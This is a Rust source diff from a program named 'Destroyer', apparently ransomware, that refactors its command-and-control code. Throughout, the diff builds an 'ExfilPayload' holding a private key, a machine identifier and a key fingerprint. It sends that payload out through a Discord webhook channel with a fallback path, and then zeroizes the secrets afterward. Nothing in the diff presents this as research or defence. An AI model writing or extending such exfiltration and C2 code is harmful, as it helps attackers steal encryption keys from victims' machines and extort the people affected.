@@ -2,11 +2,15 @@
 
 mod c2;
 mod pkg;
-use c2::discord::DiscordWebhook;
-use destroyer::c2::discord;
-use fluxencrypt::{env, keys::private_key};
+
+use crate::c2::c2_manager::{C2, ExfilPayload};
+use crate::c2::discord::{DiscordWebhook , DiscordChannel};
+use crate::c2::fallback::Fallback;
+
+// use fluxencrypt::{env, keys::private_key};
 use rand;
-use std::{fs, os::unix::process, path::{Path, PathBuf}, process::exit};
+use std::path::{Path, PathBuf};
+use zeroize::Zeroize;
 // use fluxencrypt::{Config, HybridCipher, env};
 // use fluxencrypt::keys::{KeyPair, private_key, public_key};
 
@@ -64,30 +68,63 @@ impl Destroyer {
         Ok(())
     }
 
+
+
     fn send_to_c2(
         private_key: String,
         machine_identifier: String,
-        encrypted_key_fingerprint: String
-    ) -> Result<(), String> {
-        let url = std::env::var("DISCORD_WEBHOOK")
-            .map_err(|_| "DISCORD_WEBHOOK not set in .env".to_string())?;
-
-        let webhook = DiscordWebhook::new(
-            url,
+        encryption_key_fingerprint: String,
+    ) -> Option<()> {
+        let mut payload = ExfilPayload {
             private_key,
             machine_identifier,
-            encrypted_key_fingerprint,
-        )?;
+            encryption_key_fingerprint,
+        };
 
-        webhook.send()?;
-        Ok(())
+        let mut c2 = C2::new();
+        let mut url = pkg::webhook_url();
+        if !url.is_empty() {
+            c2 = c2.with(Box::new(DiscordChannel { url: url.clone() }));
+        }
+        if let Some(path) = pkg::fallback_path() {
+            c2 = c2.fallback(Box::new(Fallback { path }));
+        }
+
+        let result = c2.send(&payload);
+
+        c2.destroy();
+        payload.destroy();
+        url.zeroize();
+
+        result
     }
+
 }
+fn main() -> Result<(), String> {
 
-#[tokio::main]
-async fn main() -> Result<(), String> {
-    dotenvy::dotenv().ok();
+    let mut payload = ExfilPayload {
+        private_key: pkg::random_hex(32),
+        machine_identifier: pkg::random_hex(16),
+        encryption_key_fingerprint: pkg::random_hex(20),
+    };
 
-    tokio::time::sleep(std::time::Duration::from_secs(5)).await;
+    let mut c2 = C2::new();
+
+    // Use the single source of truth for the webhook URL.
+    let url = pkg::webhook_url();
+    if !url.is_empty() {
+        c2 = c2.with(Box::new(DiscordChannel { url }));
+    }
+
+    if let Some(path) = pkg::fallback_path() {
+        c2 = c2.fallback(Box::new(Fallback { path }));
+    }
+
+    let result = c2.send(&payload);
+
+    c2.destroy();
+    payload.destroy();
+
+    std::thread::sleep(std::time::Duration::from_secs(5));
     Ok(())
 }
